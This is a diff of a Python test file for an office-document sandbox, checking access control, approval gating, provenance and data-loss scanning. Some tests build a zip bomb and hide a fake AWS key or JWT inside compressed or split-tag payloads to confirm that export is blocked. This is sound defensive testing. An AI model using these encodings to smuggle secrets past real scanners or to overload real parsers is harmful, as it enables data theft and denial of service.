-                {"op": "add_image", "slide_index": 2, "image_artifact_id": logo_art, "x_in": 9.5, "y_in": 0.4, "width_in": 1.5, "height_in": 0.5},
+                {
+                    "op": "add_icon",
+                    "slide_index": 2,
+                    "icon": "shield_check",
+                    "x_in": 0.7,
+                    "y_in": 0.5,
+                    "size_in": 0.5,
+                },
+                {
+                    "op": "add_image",
+                    "slide_index": 2,
+                    "image_artifact_id": logo_art,
+                    "x_in": 9.5,
+                    "y_in": 0.4,
+                    "width_in": 1.5,
+                    "height_in": 0.5,
+                },
                 {"op": "update_theme", "colors": {"accent1": "#0055AA"}, "heading_font": "Trebuchet MS"},
             ],
         },
@@ -905,16 +1006,17 @@ async def test_office_audit_security_controls_h1_h2_h4_m1_m5_m9(core, stack, wor
     )
     await tool(core, stack, t, "load_data", {"artifact_id": credit_art})
 
-    # 1. #13: Forbidden vs missing artifact return IDENTICAL errors on office_inspect and office_mutate!
     falcon_art = await artifact(
         core, stack, "room", epoch_of(core, stack, "room"), [world["falcon"]], "secret.docx", b"PK\x03\x04"
     )
-    for tname, extra in (("office_inspect", {}), ("office_mutate", {"operations": [{"op": "append_paragraph", "text": "x"}]})):
+    for tname, extra in (
+        ("office_inspect", {}),
+        ("office_mutate", {"operations": [{"op": "append_paragraph", "text": "x"}]}),
+    ):
         r_forb = await tool(core, stack, t, tname, {"artifact_id": falcon_art, **extra})
         r_miss = await tool(core, stack, t, tname, {"artifact_id": "art_nonexistent_999", **extra})
         assert r_forb.is_error and r_miss.is_error and text(r_forb) == text(r_miss)
 
-    # 2. H1: Oversize input (>10 MB) and zip-bomb inputs are rejected cleanly on BOTH artifact_id and path!
     big_art = await artifact(
         core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "huge.xlsx", b"A" * 10_500_000
     )
@@ -925,34 +1027,44 @@ async def test_office_audit_security_controls_h1_h2_h4_m1_m5_m9(core, stack, wor
     with zipfile.ZipFile(zbomb_buf, "w", zipfile.ZIP_DEFLATED) as zf:
         zf.writestr("word/document.xml", b"A" * 12_000_000)
     zb_art = await artifact(
-        core, stack, "room", epoch_of(core, stack, "room"), [world["credit"]], "bomb.docx", zbomb_buf.getvalue()
+        core,
+        stack,
+        "room",
+        epoch_of(core, stack, "room"),
+        [world["credit"]],
+        "bomb.docx",
+        zbomb_buf.getvalue(),
     )
     r_zb_art = await tool(core, stack, t, "office_inspect", {"artifact_id": zb_art})
     assert r_zb_art.is_error and "size limit" in text(r_zb_art).lower()
-    # Same zip bomb via /work path
     await tool(core, stack, t, "load_data", {"artifact_id": zb_art, "path": "bomb.docx"})
     r_zb_path = await tool(core, stack, t, "office_inspect", {"path": "bomb.docx"})
     assert r_zb_path.is_error and "size limit" in text(r_zb_path).lower()
 
-    # 3. M1: Post-load errors carry label_ids in _meta.conclave and record the read on core!
     t_m1 = task()
     created_xl = await tool(
         core,
         stack,
         t,
         "office_create",
-        {"format": "xlsx", "path": "m1/book.xlsx", "title": "Secret Model", "tables": [{"name": "T", "columns": ["A"], "rows": [[1.0]]}]},
+        {
+            "format": "xlsx",
+            "path": "m1/book.xlsx",
+            "title": "Secret Model",
+            "tables": [{"name": "T", "columns": ["A"], "rows": [[1.0]]}],
+        },
     )
     xl_art_id = payload(created_xl)["artifact_id"]
-    err_insp = await tool(core, stack, t_m1, "office_inspect", {"artifact_id": xl_art_id, "sheet_name": "DoesNotExist"})
+    err_insp = await tool(
+        core, stack, t_m1, "office_inspect", {"artifact_id": xl_art_id, "sheet_name": "DoesNotExist"}
+    )
     assert err_insp.is_error
-    assert world["credit"] in labels(err_insp), "M1: error result after reading labeled artifact must carry labels"
+    assert world["credit"] in labels(err_insp), (
+        "M1: error result after reading labeled artifact must carry labels"
+    )
     m1_ledger = core.get(f"{s}/v1/tasks/{t_m1}/label-set").json()["label_ids"]
     assert world["credit"] in m1_ledger
 
-    # 4. H4 + N3 + Issue 1: Recursive nested OOXML, .docm/.xlsb/renamed ZIP, 1-byte prefixed ZIP,
-    #    secret-in-prefix-before-ZIP, ZIP archive comment, xz/gzip/bz2, UTF-16, XML entities,
-    #    >500-char split-run tag, AND 262KB chunk-boundary tag-split scans in sandbox.export!
     await tool(
         core,
         stack,
@@ -1019,11 +1131,10 @@ async def test_office_audit_security_controls_h1_h2_h4_m1_m5_m9(core, stack, wor
         "secret.xz",
     ):
         exp_bad = await tool(core, stack, t, "export", {"path": bad_path})
-        assert exp_bad.is_error and "credential" in text(exp_bad).lower(), f"H4/N3/Issue 1 failed to block {bad_path}: {text(exp_bad)}"
+        assert exp_bad.is_error and "credential" in text(exp_bad).lower(), (
+            f"H4/N3/Issue 1 failed to block {bad_path}: {text(exp_bad)}"
+        )
 
-    # 5. H2 + M5 + N6: sandbox.export policy governs office_create/office_mutate(export_artifact=True),
-    #    toggling export_artifact=False->True invalidates approval, card shows source/output_path,
-    #    sibling task reads do NOT break approval retry, AND exported bytes match the EXACT approved SHA-256!
     pol_exp = core.post(
         f"{s}/v1/approval-policies",
         json={
@@ -1047,36 +1158,44 @@ async def test_office_audit_security_controls_h1_h2_h4_m1_m5_m9(core, stack, wor
         },
     ).json()
     try:
-        # H2: sandbox.load_data policy gates office_inspect and office_preview_slides with artifact_id!
         gated_insp = await tool(core, stack, t, "office_inspect", {"artifact_id": xl_art_id})
         assert not gated_insp.is_error and gated_insp.meta["conclave"]["status"] == "approval_required"
         gated_prev = await tool(core, stack, t, "office_preview_slides", {"artifact_id": xl_art_id})
         assert not gated_prev.is_error and gated_prev.meta["conclave"]["status"] == "approval_required"
-        core.patch(f"{s}/v1/approval-policies/{pol_load['policy_id']}", json={"actor": "sb_comp", "enabled": False}).raise_for_status()
+        core.patch(
+            f"{s}/v1/approval-policies/{pol_load['policy_id']}", json={"actor": "sb_comp", "enabled": False}
+        ).raise_for_status()
 
-        # H2: office_create(export_artifact=False) does NOT trigger sandbox.export policy!
         local_only = await tool(
             core,
             stack,
             t,
             "office_create",
-            {"format": "docx", "path": "h2/local.docx", "title": "Local Memo", "sections": [{"heading": "H", "text": "Draft"}], "export_artifact": False},
+            {
+                "format": "docx",
+                "path": "h2/local.docx",
+                "title": "Local Memo",
+                "sections": [{"heading": "H", "text": "Draft"}],
+                "export_artifact": False,
+            },
         )
         assert not local_only.is_error and "artifact_id" not in payload(local_only)
 
-        # H2: office_create(export_artifact=True) DOES trigger sandbox.export policy!
         gated_create = await tool(
             core,
             stack,
             t,
             "office_create",
-            {"format": "docx", "path": "h2/local.docx", "title": "Local Memo", "sections": [{"heading": "H", "text": "Draft"}], "export_artifact": True},
+            {
+                "format": "docx",
+                "path": "h2/local.docx",
+                "title": "Local Memo",
+                "sections": [{"heading": "H", "text": "Draft"}],
+                "export_artifact": True,
+            },
         )
         assert not gated_create.is_error and gated_create.meta["conclave"]["status"] == "approval_required"
 
-        # H2 + M5 + N6: office_mutate(export_artifact=True) triggers sandbox.export policy, shows source/output_path on card,
-        # succeeds on retry even after a sibling child task records a brand-new read during approval wait,
-        # AND the exported artifact bytes have the EXACT SHA-256 that was approved!
         mut_args = {
             "path": "h2/local.docx",
             "output_path": "h2/mutated.docx",
@@ -1093,26 +1212,41 @@ async def test_office_audit_security_controls_h1_h2_h4_m1_m5_m9(core, stack, wor
         assert card["summary"]["export_artifact"] is True
         approved_sha = card["summary"]["content_sha256"]
 
-        # Sibling child task reads a new source while approval is pending!
         sibling = task(parent=t)
         core.post(
             f"{s}/v1/tasks/{sibling}/reads",
-            json={"server": "docs", "items": [{"label_id": world["credit"], "object_ref": "doc-sibling-new#0"}]},
+            json={
+                "server": "docs",
+                "items": [{"label_id": world["credit"], "object_ref": "doc-sibling-new#0"}],
+            },
         ).raise_for_status()
 
-        assert core.post(f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}).json()["status"] == "approved"
+        assert (
+            core.post(
+                f"{s}/v1/approvals/{apr_id}/decide", json={"principal_id": "ana", "allow": True}
+            ).json()["status"]
+            == "approved"
+        )
         retry_mut = await tool(core, stack, t, "office_mutate", mut_args)
-        assert not retry_mut.is_error and payload(retry_mut)["artifact_id"].startswith("art_"), "M5: retry failed after sibling read"
+        assert not retry_mut.is_error and payload(retry_mut)["artifact_id"].startswith("art_"), (
+            "M5: retry failed after sibling read"
+        )
         import hashlib
+
         mut_rec = core.get(f"{s}/v1/artifacts/{payload(retry_mut)['artifact_id']}").json()
         exported_bytes = await ArtifactStore().get(mut_rec["uri"])
-        assert "sha256:" + hashlib.sha256(exported_bytes).hexdigest() == approved_sha, "N6: exported bytes must EXACTLY match approved SHA-256"
+        assert "sha256:" + hashlib.sha256(exported_bytes).hexdigest() == approved_sha, (
+            "N6: exported bytes must EXACTLY match approved SHA-256"
+        )
         assert "docs:doc-sibling-new#0" in payload(retry_mut)["sources"]
     finally:
-        core.patch(f"{s}/v1/approval-policies/{pol_exp['policy_id']}", json={"actor": "sb_comp", "enabled": False}).raise_for_status()
-        core.patch(f"{s}/v1/approval-policies/{pol_load['policy_id']}", json={"actor": "sb_comp", "enabled": False}).raise_for_status()
+        core.patch(
+            f"{s}/v1/approval-policies/{pol_exp['policy_id']}", json={"actor": "sb_comp", "enabled": False}
+        ).raise_for_status()
+        core.patch(
+            f"{s}/v1/approval-policies/{pol_load['policy_id']}", json={"actor": "sb_comp", "enabled": False}
+        ).raise_for_status()
 
-    # 6. M9: office_inspect is included in downstream authoritative provenance sources!
     insp_ok = await tool(core, stack, t, "office_inspect", {"path": "h2/mutated.docx"})
     assert not insp_ok.is_error
     after_insp = await tool(
@@ -1120,7 +1254,12 @@ async def test_office_audit_security_controls_h1_h2_h4_m1_m5_m9(core, stack, wor
         stack,
         t,
         "office_create",
-        {"format": "docx", "path": "m9/summary.docx", "title": "Summary", "sections": [{"heading": "H", "text": "Done"}]},
+        {
+            "format": "docx",
+            "path": "m9/summary.docx",
+            "title": "Summary",
+            "sections": [{"heading": "H", "text": "Done"}],
+        },
     )
     assert not after_insp.is_error and "sandbox:office:inspect:mutated.docx" in payload(after_insp)["sources"]
 
@@ -1141,7 +1280,9 @@ def test_pass2_formula_linear_time_and_pdf_table_wrapping_symbols():
     pdf_bytes = build_ic_memo_pdf(
         title="Covenant Monitor Δ Review",
         subtitle="Threshold ≥ 4.50x → Action",
-        sections=[{"heading": "Summary", "bullets": ["Leverage Δ = +0.85x (−15 bps headroom) ≥ 4.50x → review"]}],
+        sections=[
+            {"heading": "Summary", "bullets": ["Leverage Δ = +0.85x (−15 bps headroom) ≥ 4.50x → review"]}
+        ],
         tables=[
             {
                 "name": "Covenant Table",
@@ -1181,7 +1322,6 @@ async def test_port_audit_outer_dlp_scan_multipart_gzip_and_office_epoch_bounds(
     fake_key = b"AKIAIOSFODNN7EXAMPLE"
     benign = b"benign financial text\n"
 
-    # 1a. Appended key after gzip, bz2, xz, and tar MUST be refused!
     assert _scan_payload(gzip.compress(benign) + fake_key) is not None
     assert _scan_payload(bz2.compress(benign) + fake_key) is not None
     assert _scan_payload(lzma.compress(benign) + fake_key) is not None
@@ -1193,11 +1333,9 @@ async def test_port_audit_outer_dlp_scan_multipart_gzip_and_office_epoch_bounds(
         tf.addfile(ti, io.BytesIO(benign))
     assert _scan_payload(tar_buf.getvalue() + fake_key) is not None
 
-    # 1b. Multi-part concatenated gzip with key in 2nd member MUST be refused!
     multipart_gz = gzip.compress(benign) + gzip.compress(b"second part " + fake_key)
     assert _scan_payload(multipart_gz) is not None
 
-    # 1c. Snapshot containing an appended-key gzip member MUST be refused!
     snap_buf = io.BytesIO()
     with tarfile.open(fileobj=snap_buf, mode="w:gz") as tf:
         payload_gz = gzip.compress(benign) + fake_key
@@ -1206,14 +1344,11 @@ async def test_port_audit_outer_dlp_scan_multipart_gzip_and_office_epoch_bounds(
         tf.addfile(ti, io.BytesIO(payload_gz))
     assert _scan_tar_gz(snap_buf.getvalue()) is not None
 
-    # 1d. Benign compressed streams still pass cleanly!
     assert _scan_payload(gzip.compress(benign)) is None
     assert _scan_payload(gzip.compress(benign) + gzip.compress(b"part two clean")) is None
     assert _scan_payload(bz2.compress(benign)) is None
     assert _scan_payload(lzma.compress(benign)) is None
 
-    # 1e. XML/HTML tag-stripping DLP catches split keys after prose `<` + apostrophe AND quoted `>` / comments,
-    # AND linear JWT matcher handles 256 KB of repeated `eyJ` in < 0.5s while blocking real JWTs!
     import time
 
     for tricky_xml in (
@@ -1228,7 +1363,6 @@ async def test_port_audit_outer_dlp_scan_multipart_gzip_and_office_epoch_bounds(
     assert (time.monotonic() - t_j) < 0.5
     assert _scan_payload(b"prefix eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiJhbmEifQ.sig_0123456789abcd") is not None
 
-    # 2. Private-room pre-join epoch bounds apply to office_inspect, office_export_html, and office_mutate!
     s = stack["session"].url
     ep_room = core.post(
         f"{s}/v1/spaces",
@@ -1240,7 +1374,6 @@ async def test_port_audit_outer_dlp_scan_multipart_gzip_and_office_epoch_bounds(
         provenance=DeliverableProvenance(space_id=ep_room, epoch=1, task_id="t_ep1", root_task_id="t_ep1"),
     )
     art_ep1 = await artifact(core, stack, ep_room, 1, [world["credit"]], "prejoin.docx", docx_bytes)
-    # Ben joins at epoch 2 -> starts a task as Ben -> ALL Office artifact_id tools must refuse pre-join art_ep1!
     core.post(
         f"{s}/v1/spaces/{ep_room}/members", json={"principal_id": "ben", "added_by": "ana"}
     ).raise_for_status()
@@ -1269,7 +1402,6 @@ def test_excel_sort_rows_and_clear_fill_preserve_formulas_and_styles():
     import duke_sheets
     from sandbox_mcp.office import _duke_save_bytes, _shift_formula_row_refs, mutate_xlsx
 
-    # Verify cross-sheet range refs stay untouched while same-sheet relative row refs shift cleanly.
     assert _shift_formula_row_refs("=H5*J5/100+$H$15+SUM(B5:D5)+'Sector Summary'!B5:C5", 5, 8) == (
         "=H8*J8/100+$H$15+SUM(B8:D8)+'Sector Summary'!B5:C5"
     )
@@ -1298,11 +1430,14 @@ def test_excel_sort_rows_and_clear_fill_preserve_formulas_and_styles():
     ws0.set_formula("E8", "=SUM(E5:E7)")
     raw = _duke_save_bytes(wb0)
 
-    # Apply background colors then sort alphabetically by Ticker (col B) and clear fills.
     styled, _ = mutate_xlsx(
         raw,
         [
-            {"op": "set_range_style", "range": "A4:E8", "style": {"fill": {"color": "#E8EEF9"}, "font": {"bold": True}}},
+            {
+                "op": "set_range_style",
+                "range": "A4:E8",
+                "style": {"fill": {"color": "#E8EEF9"}, "font": {"bold": True}},
+            },
             {"op": "sort_rows", "start_row": 5, "end_row": 7, "sort_by_column": "B", "order": "asc"},
             {"op": "clear_fill", "range": "A4:E8"},
         ],
@@ -1320,12 +1455,10 @@ def test_excel_sort_rows_and_clear_fill_preserve_formulas_and_styles():
     assert round(ws.get_calculated_value_at(7, 4).to_python(), 3) == round(
         (48.0 * 98.4 + 95.0 * 101.2 + 100.0 * 96.5) / 100.0, 3
     )
-    # Fill cleared while font bold preserved!
     st5 = ws.get_cell_style("A5")
     assert st5.fill.fill_type == "none"
     assert st5.font.bold is True
 
-    # Unsupported op lists valid ops clearly so agents never guess blindly.
     with pytest.raises(ValueError, match="Supported ops:.*sort_rows.*clear_fill"):
         mutate_xlsx(raw, [{"op": "bogus_op"}])
 
@@ -1349,13 +1482,18 @@ def test_modern_16x9_pptx_kpis_charts_tables_determinism_and_schema_validation()
     sections = [
         {
             "kicker": "PORTFOLIO SNAPSHOT",
-            "title": "Executive Summary",  # forgiving alias for `heading`
+            "title": "Executive Summary",
             "subtitle": "Combined $670M gross exposure with 72.8% Investment Grade credit quality.",
             "metrics": [
                 {"label": "Gross Exposure", "value": "$670M", "delta": "+4.2% QoQ", "tone": "positive"},
                 {"label": "Limit Utilization", "value": "56.1%", "delta": "$525M headroom"},
                 {"label": "IG Allocation", "value": "72.8%", "delta": "+180 bps vs Q3", "tone": "positive"},
-                {"label": "Unrealized P&L", "value": "+$18.4M", "delta": "Across 14 positions", "tone": "positive"},
+                {
+                    "label": "Unrealized P&L",
+                    "value": "+$18.4M",
+                    "delta": "Across 14 positions",
+                    "tone": "positive",
+                },
             ],
             "columns": [
                 {
@@ -1373,7 +1511,11 @@ def test_modern_16x9_pptx_kpis_charts_tables_determinism_and_schema_validation()
                     ],
                 },
             ],
-            "callout": {"title": "Committee Action", "text": "Maintain current credit limits and approve +$25M Utilities IG allocation.", "tone": "positive"},
+            "callout": {
+                "title": "Committee Action",
+                "text": "Maintain current credit limits and approve +$25M Utilities IG allocation.",
+                "tone": "positive",
+            },
         },
         {
             "kicker": "SECTOR ALLOCATION",
@@ -1438,9 +1580,8 @@ def test_modern_16x9_pptx_kpis_charts_tables_determinism_and_schema_validation()
         provenance=prov,
         theme="institutional",
     )
-    # 100% byte-deterministic across retries even with rendered matplotlib PNGs!
     assert b1 == b2
-    assert meta1["slide_count"] == 5  # Cover + 4 slides (no junk provenance slide by default)
+    assert meta1["slide_count"] == 5
     verify_office_output_invariants(b1, fmt="pptx", expected_provenance=prov)
 
     with zipfile.ZipFile(io.BytesIO(b1)) as zf:
@@ -1450,7 +1591,6 @@ def test_modern_16x9_pptx_kpis_charts_tables_determinism_and_schema_validation()
         assert "ppt/media/chart1.png" in names
         assert "ppt/media/chart2.png" in names
         assert 'Extension="png"' in zf.read("[Content_Types].xml").decode("utf-8")
-        # Provenance stored cleanly in slide 1 speaker notes + custom props + subtle slide footers (no internal IDs on slides).
         assert "CONCLAVE VERIFIED" in zf.read("ppt/notesSlides/notesSlide1.xml").decode("utf-8")
         s2_xml = zf.read("ppt/slides/slide2.xml").decode("utf-8")
         assert "Executive Summary" in s2_xml
@@ -1458,28 +1598,33 @@ def test_modern_16x9_pptx_kpis_charts_tables_determinism_and_schema_validation()
         assert "tsk_demo" not in s2_xml
         assert "No items." not in s2_xml
 
-    # Table `headers` alias (common LLM schema variant) renders exact headers rather than "Col 1".
     b_hdr, _ = create_pptx(
         title="Header Alias Check",
-        sections=[{"heading": "Holdings", "table": {"headers": ["Issuer", "Notional"], "rows": [["Northwind", "$68M"]]}}],
+        sections=[
+            {
+                "heading": "Holdings",
+                "table": {"headers": ["Issuer", "Notional"], "rows": [["Northwind", "$68M"]]},
+            }
+        ],
         provenance=prov,
     )
     with zipfile.ZipFile(io.BytesIO(b_hdr)) as zf:
         s2_hdr = zf.read("ppt/slides/slide2.xml").decode("utf-8")
         assert "Issuer" in s2_hdr and "Notional" in s2_hdr and "Col 1" not in s2_hdr
 
-    # Optional provenance appendix slide and dark midnight theme work cleanly.
     b_dark, meta_dark = create_pptx(
         title="Midnight Executive Deck",
-        sections=[{"layout": "section", "heading": "Part I: Macro"}, {"heading": "Rates", "content": ["Fed on hold"]}],
+        sections=[
+            {"layout": "section", "heading": "Part I: Macro"},
+            {"heading": "Rates", "content": ["Fed on hold"]},
+        ],
         provenance=prov,
         theme="midnight",
         include_provenance_slide=True,
     )
-    assert meta_dark["slide_count"] == 4  # Cover + Divider + Rates + Provenance appendix
+    assert meta_dark["slide_count"] == 4
     verify_office_output_invariants(b_dark, fmt="pptx", expected_provenance=prov)
 
-    # Empty section raises a clear, actionable ValueError instead of generating blank "Analysis / No items." slides!
     with pytest.raises(ValueError, match="slide section 1.*has no content"):
         create_pptx(title="Broken", sections=[{"unknown_field": 123}], provenance=prov)
 
@@ -1501,7 +1646,6 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
 
     s = stack["session"].url
     t = task(space="personal_ana", who="ana")
-    # Record a real primary source read on the task tree before generating deliverables.
     core.post(
         f"{s}/v1/tasks/{t}/reads",
         json={
@@ -1516,7 +1660,6 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
         },
     ).raise_for_status()
 
-    # 1. Create an Excel deliverable and verify real primary source is embedded (NOT "workspace-derived").
     xl = await tool(
         core,
         stack,
@@ -1539,7 +1682,6 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
         assert "exp-northwind-q4" in custom_xml
         assert "workspace-derived" not in custom_xml
 
-    # 2. Verify render_deliverable (PDF) also embeds real cited sources instead of "workspace-derived".
     pdf = await tool(
         core,
         stack,
@@ -1556,12 +1698,10 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
     pdf_out = payload(pdf)
     assert any("exp-northwind-q4" in str(src) for src in pdf_out["sources"])
 
-    # 3. Verify office_mutate does NOT taint sandbox_workspace before an approval passes!
     ep = epoch_of(core, stack, "personal_ana")
     falcon_xl = await artifact(
         core, stack, "personal_ana", ep, [world["falcon"]], "falcon_base.xlsx", xl_bytes
     )
-    # Add a compliance approval policy on sandbox.export for personal_ana.
     core.post(
         f"{s}/v1/principals",
         json={
@@ -1589,7 +1729,6 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
     ).json()
     try:
         t_mut = task(space="personal_ana", who="ana")
-        # Initialize sandbox with clean file only.
         await tool(core, stack, t_mut, "write_file", {"path": "notes.txt", "content": "clean"})
         pending = await tool(
             core,
@@ -1609,26 +1748,29 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
         apr_row = core.get(f"{s}/v1/approvals/{aid}", params={"viewer": "sbx_comp"}).json()
         approved_sha = apr_row["summary"]["args"]["content_sha256"]
 
-        # Critical invariant: because falcon_xl bytes entered the live executor sandbox to render the approval
-        # preview, both session and sandbox MUST ALREADY be tainted with world["falcon"], while /work must NOT
-        # receive out/falcon_v2.xlsx until approval passes!
         with psycopg.connect(os.environ["SANDBOX_DB_URL"]) as conn:
             row = conn.execute(
                 "select s.label_ids, b.label_ids from sandbox_session s join sandbox b using (sandbox_id) "
                 "where s.space_id = 'personal_ana' and s.state not in ('closing', 'closed', 'failed')"
             ).fetchone()
             assert row is not None
-            assert world["falcon"] in (row[0] or []), "session must be tainted before falcon bytes enter sandbox!"
-            assert world["falcon"] in (row[1] or []), "sandbox must be tainted before falcon bytes enter sandbox!"
+            assert world["falcon"] in (row[0] or []), (
+                "session must be tainted before falcon bytes enter sandbox!"
+            )
+            assert world["falcon"] in (row[1] or []), (
+                "sandbox must be tainted before falcon bytes enter sandbox!"
+            )
         listed_pre = payload(await tool(core, stack, t_mut, "list_files", {}))
         assert all(f["path"] != "out/falcon_v2.xlsx" for f in listed_pre["files"]), (
             "pre-approval office_mutate must not write output into /work!"
         )
 
-        # Now add a sibling read BEFORE approving and retrying -> approved SHA still matches deterministically!
         core.post(
             f"{s}/v1/tasks/{t_mut}/reads",
-            json={"server": "store1", "items": [{"label_id": world["credit"], "object_ref": "late-sibling-ref"}]},
+            json={
+                "server": "store1",
+                "items": [{"label_id": world["credit"], "object_ref": "late-sibling-ref"}],
+            },
         ).raise_for_status()
         core.post(
             f"{s}/v1/approvals/{aid}/decide", json={"principal_id": "sbx_comp", "allow": True}
@@ -1648,19 +1790,21 @@ async def test_deliverables_embed_real_cited_sources_deterministically_and_no_pr
         d_out = payload(done)
         assert d_out["content_sha256"] == approved_sha
         assert d_out.get("artifact_id")
-        # After approval passes, both session and sandbox ARE tainted with falcon_xl's label!
         with psycopg.connect(os.environ["SANDBOX_DB_URL"]) as conn:
             row2 = conn.execute(
                 "select s.label_ids, b.label_ids from sandbox_session s join sandbox b using (sandbox_id) "
                 "where s.space_id = 'personal_ana' and s.state not in ('closing', 'closed', 'failed')"
             ).fetchone()
-            assert row2 is not None and world["falcon"] in (row2[0] or []) and world["falcon"] in (row2[1] or [])
+            assert (
+                row2 is not None and world["falcon"] in (row2[0] or []) and world["falcon"] in (row2[1] or [])
+            )
     finally:
         core.delete(f"{s}/v1/approval-policies/{pol['policy_id']}", params={"actor": "sbx_comp"})
 
 
-
-async def test_an_edit_of_an_older_version_never_replaces_what_somebody_saved_since(core, stack, world, task, monkeypatch):
+async def test_an_edit_of_an_older_version_never_replaces_what_somebody_saved_since(
+    core, stack, world, task, monkeypatch
+):
     """CC-2: "Revise with agent" on v1 of a Word file used to save v3 without what a person had put in v2."""
     import os
     from pathlib import Path
@@ -1674,7 +1818,13 @@ async def test_an_edit_of_an_older_version_never_replaces_what_somebody_saved_si
         return tool(core, stack, t, "office_mutate", {**target, "operations": ops, **more})
 
     def stored() -> int:
-        return len(list(Path(os.environ["CONCLAVE_ARTIFACT_BASE"].removeprefix("file://")).glob("personal_ana/**/*newer.docx")))
+        return len(
+            list(
+                Path(os.environ["CONCLAVE_ARTIFACT_BASE"].removeprefix("file://")).glob(
+                    "personal_ana/**/*newer.docx"
+                )
+            )
+        )
 
     def record(artifact_id):
         return core.get(f"{s}/v1/artifacts/{artifact_id}").json()
@@ -1688,18 +1838,30 @@ async def test_an_edit_of_an_older_version_never_replaces_what_somebody_saved_si
         assert r.status_code == 201, r.text
         return r.json()["artifact_id"]
 
-    made = await tool(core, stack, t, "office_create", {
-        "format": "docx", "path": "memos/newer.docx", "title": "Memo",
-        "sections": [{"heading": "Summary", "text": "Exposure is $15M. Outlook stable."}],
-    })
+    made = await tool(
+        core,
+        stack,
+        t,
+        "office_create",
+        {
+            "format": "docx",
+            "path": "memos/newer.docx",
+            "title": "Memo",
+            "sections": [{"heading": "Summary", "text": "Exposure is $15M. Outlook stable."}],
+        },
+    )
     assert not made.is_error, text(made)
     v1 = payload(made)["artifact_id"]
-    # Ana's version: the same file with another outlook, made here in a scratch copy that isn't saved as a file.
-    hers = await edit({"path": "memos/newer.docx"}, "Outlook stable", "Outlook negative", output_path="hers.docx", artifact_name="hers.docx")
+    hers = await edit(
+        {"path": "memos/newer.docx"},
+        "Outlook stable",
+        "Outlook negative",
+        output_path="hers.docx",
+        artifact_name="hers.docx",
+    )
     assert not hers.is_error, text(hers)
     v2 = await by_ana(v1, await ArtifactStore().get(record(payload(hers)["artifact_id"])["uri"]))
 
-    # Naming v1 is refused with core's own words, and leaves no stored file and no changed working file behind.
     before = stored()
     old = await edit({"artifact_id": v1}, "$15M", "$18M", output_path="memos/newer.docx")
     assert old.is_error and "Somebody saved version 2" in text(old) and v2 in text(old), text(old)
@@ -1707,14 +1869,16 @@ async def test_an_edit_of_an_older_version_never_replaces_what_somebody_saved_si
     kept = await tool(core, stack, t, "office_export_html", {"path": "memos/newer.docx"})
     assert "$15M" in payload(kept)["content"] and "$18M" not in payload(kept)["content"]
 
-    # Somebody saving right between the question and the save is caught by the save itself.
     ask = CoreClient.artifact
     with monkeypatch.context() as m:
-        m.setattr(CoreClient, "artifact", lambda self, aid, *, task_id=None, to_revise=False: ask(self, aid, task_id=task_id))
+        m.setattr(
+            CoreClient,
+            "artifact",
+            lambda self, aid, *, task_id=None, to_revise=False: ask(self, aid, task_id=task_id),
+        )
         late = await edit({"artifact_id": v1}, "$15M", "$18M", output_path="late/newer.docx")
     assert late.is_error and "Somebody saved version 2" in text(late) and "409" not in text(late), text(late)
 
-    # On the version it was told to use, the edit goes through with Ana's change in it, and the run can go on from there.
     new = await edit({"artifact_id": v2}, "$15M", "$18M")
     assert not new.is_error, text(new)
     v3 = payload(new)["artifact_id"]
@@ -1724,7 +1888,6 @@ async def test_an_edit_of_an_older_version_never_replaces_what_somebody_saved_si
     by_path = await edit({"path": "mutated/newer.docx"}, "$19M", "$20M")
     assert [record(payload(r)["artifact_id"])["version"] for r in (new, by_id, by_path)] == [3, 4, 5]
 
-    # An edit that isn't saved as a file has nothing to replace.
     draft = await edit({"artifact_id": v1}, "$15M", "$18M", output_path="draft.docx", export_artifact=False)
     assert not draft.is_error, text(draft)
 
@@ -1747,9 +1910,10 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     Image.new("RGB", (80, 60), (0, 58, 112)).save(img_buf, format="PNG")
     img_bytes = img_buf.getvalue()
     img_art = await artifact(core, stack, "personal_ana", ep, [world["credit"]], "chart_img.png", img_bytes)
-    falcon_img = await artifact(core, stack, "personal_ana", ep, [world["falcon"]], "secret_img.png", img_bytes)
+    falcon_img = await artifact(
+        core, stack, "personal_ana", ep, [world["falcon"]], "secret_img.png", img_bytes
+    )
 
-    # 1. H1: >20 section images rejected before fetching
     too_many = await tool(
         core,
         stack,
@@ -1764,7 +1928,6 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     )
     assert too_many.is_error and "at most 20" in text(too_many)
 
-    # 1b. H1: repeated references to the same artifact are deduplicated cleanly
     dedup_ok = await tool(
         core,
         stack,
@@ -1780,7 +1943,6 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     assert not dedup_ok.is_error, text(dedup_ok)
     assert payload(dedup_ok)["slide_count"] == 6
 
-    # 2. H1 / M7: >4 combined custom fonts rejected
     too_many_fonts = await tool(
         core,
         stack,
@@ -1796,7 +1958,6 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
     )
     assert too_many_fonts.is_error and "at most 4 custom fonts" in text(too_many_fonts)
 
-    # 3. M1: Corrupted ZIP template with `falcon` label fails WITH `falcon` label on error & core read log!
     bad_zip = b"PK\x03\x04corrupted-not-a-valid-zip-archive"
     bad_tpl_art = await artifact(core, stack, "personal_ana", ep, [world["falcon"]], "bad_tpl.potx", bad_zip)
     t_m1 = task(space="personal_ana")
@@ -1814,9 +1975,10 @@ async def test_corporate_pptx_audit_h1_caps_dedup_m1_labeled_errors_and_potx_exp
         },
     )
     assert bad_res.is_error, text(bad_res)
-    assert world["falcon"] in labels(bad_res), f"expected falcon label on template error, got {labels(bad_res)}"
+    assert world["falcon"] in labels(bad_res), (
+        f"expected falcon label on template error, got {labels(bad_res)}"
+    )
 
-    # 4. M1 (mutate): op 0 loads labeled `falcon` image, op 1 references missing image -> error carries `falcon` label!
     t_m1_mut = task(space="personal_ana")
     base_deck, _ = create_pptx(
         title="Base",
